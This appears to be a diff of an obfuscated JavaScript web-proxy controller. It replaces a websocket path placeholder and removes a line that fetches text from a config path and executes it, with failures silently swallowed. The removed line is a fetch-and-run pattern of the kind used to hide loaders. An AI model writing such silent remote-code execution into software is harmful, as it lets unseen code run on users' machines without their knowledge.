@@ -1189,7 +1189,7 @@ async function startController() {
 	const controller = new $plkmzCore.Controller({
 		serviceworker: navigator.serviceWorker.controller ?? reg.active,
 		transport: new LibcurlTransport.LibcurlClient({
-			wx: `${wsProtocol}//${location.host}__WSP__`,
+			wx: `${wsProtocol}//${location.host}/cJRPQJ9zV7nQ`,
 		}),
 		config: {
 			prefix: "\x2f\x7e\x2f",
@@ -1202,7 +1202,6 @@ async function startController() {
 		sableConfig: { maskedfiles: ["\x71\x2e\x69", "\x70\x2e\x77"] },
 	});
 	await controller.wait();
-	try { await controller.execute(await (await fetch(configPath())).text()); } catch {}
 	return controller;
 }
 function getController() {
